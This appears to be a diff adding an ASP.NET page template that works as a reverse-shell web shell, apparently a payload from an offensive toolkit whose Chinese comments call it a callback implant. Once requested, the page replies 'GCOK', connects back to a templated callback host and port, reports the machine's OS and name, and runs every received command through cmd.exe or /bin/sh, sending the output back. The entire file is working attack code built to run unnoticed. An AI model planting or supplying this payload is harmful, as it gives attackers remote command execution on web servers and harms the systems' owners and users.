@@ -1,0 +1,72 @@
+<%@ Page Language="C#" %>
+<%@ Import Namespace="System" %>
+<%@ Import Namespace="System.Net.Sockets" %>
+<%@ Import Namespace="System.Text" %>
+<%@ Import Namespace="System.Diagnostics" %>
+<%
+// 反弹执行件（GC1 协议——gouchen 语言包；占位符渲染后使用）
+// HTTP 触发面：先回固定长度确认体（GCOK）再后台回连——触发请求不等回连。
+string gcHost = "{callback_host}";
+int gcPort = int.Parse("{callback_port}");
+string gcToken = "{token}";
+string gcIdent = Environment.OSVersion.Platform + " " + Environment.OSVersion.Version
+    + "@" + Environment.MachineName;
+Response.ContentType = "text/plain";
+Response.AppendHeader("Content-Length", "4");
+Response.Write("GCOK");
+Response.Flush();
+System.Threading.Thread gcThread = new System.Threading.Thread(delegate() {
+    try {
+        using (TcpClient gcSock = new TcpClient()) {
+            gcSock.Connect(gcHost, gcPort);
+            NetworkStream gcSt = gcSock.GetStream();
+            Encoding gcEnc = Encoding.UTF8;
+            byte[] gcGreet = gcEnc.GetBytes("GC1 " + gcToken + " " + gcIdent + "\n");
+            gcSt.Write(gcGreet, 0, gcGreet.Length);
+            gcSt.Flush();
+            System.IO.MemoryStream gcAcc = new System.IO.MemoryStream();
+            while (true) {
+                int gcB = gcSt.ReadByte();
+                if (gcB < 0) { break; }
+                if (gcB == 10) {
+                    string gcCmd = gcEnc.GetString(gcAcc.ToArray()).Trim();
+                    gcAcc = new System.IO.MemoryStream();
+                    if (gcCmd.Length == 0) { continue; }
+                    string gcRc;
+                    byte[] gcOut;
+                    try {
+                        bool gcWin = Environment.OSVersion.Platform.ToString().StartsWith("Win");
+                        ProcessStartInfo gcPi = new ProcessStartInfo();
+                        gcPi.FileName = gcWin ? "cmd.exe" : "/bin/sh";
+                        gcPi.Arguments = gcWin ? "/c " + gcCmd + " 2>&1" : "-c " + gcCmd + " 2>&1";
+                        gcPi.UseShellExecute = false;
+                        gcPi.RedirectStandardOutput = true;
+                        gcPi.CreateNoWindow = true;
+                        using (Process gcP = Process.Start(gcPi)) {
+                            string gcSo = gcP.StandardOutput.ReadToEnd();
+                            gcP.WaitForExit(120000);
+                            if (!gcP.HasExited) { gcP.Kill(); }
+                            if (gcSo.Length > 65536) { gcSo = gcSo.Substring(0, 65536); }
+                            gcOut = gcEnc.GetBytes(gcSo);
+                            gcRc = gcP.HasExited ? gcP.ExitCode.ToString() : "124";
+                        }
+                    } catch (Exception) {
+                        gcRc = "127";
+                        gcOut = gcEnc.GetBytes("gc: exec failed");
+                    }
+                    byte[] gcHead = gcEnc.GetBytes("GC2 " + gcRc + " " + gcOut.Length + "\n");
+                    gcSt.Write(gcHead, 0, gcHead.Length);
+                    gcSt.Write(gcOut, 0, gcOut.Length);
+                    gcSt.Flush();
+                } else {
+                    gcAcc.WriteByte((byte)gcB);
+                }
+            }
+        }
+    } catch (Exception) {
+        // 回连失败静默退出（触发面已回 GCOK——诊断走监听侧）
+    }
+});
+gcThread.IsBackground = true;
+gcThread.Start();
+%>
